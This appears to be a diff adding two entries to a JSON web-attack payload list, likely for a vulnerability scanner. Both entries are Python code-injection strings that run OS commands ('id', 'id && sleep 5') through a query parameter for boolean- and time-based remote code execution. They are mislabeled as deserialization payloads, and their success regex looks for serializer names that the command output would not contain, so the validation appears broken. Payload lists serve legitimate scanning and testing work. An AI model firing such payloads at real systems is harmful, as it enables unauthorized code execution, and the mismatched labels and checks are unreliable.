@@ -2638,5 +2638,27 @@
       "expected_status_code": 200,
       "success_regex": "unserialize|ObjectInputStream|pickle"
     }
+  },
+  {
+    "payload_id": "OWP-475051",
+    "vulnerability_category": "Software & Data Integrity Failures (Deserialization)",
+    "target_technology": "Generic",
+    "injection_point": "query_parameter",
+    "payload_string": "1 / (__import__(\"os\").popen(\"id\")._proc.wait() == 0) # Boolean-Based RCE",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "unserialize|ObjectInputStream|pickle"
+    }
+  },
+  {
+    "payload_id": "OWP-475052",
+    "vulnerability_category": "Software & Data Integrity Failures (Deserialization)",
+    "target_technology": "Generic",
+    "injection_point": "query_parameter",
+    "payload_string": "__import__(\"os\").popen(\"id && sleep 5\").read() # Time-Based RCE",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "unserialize|ObjectInputStream|pickle"
+    }
   }
 ]
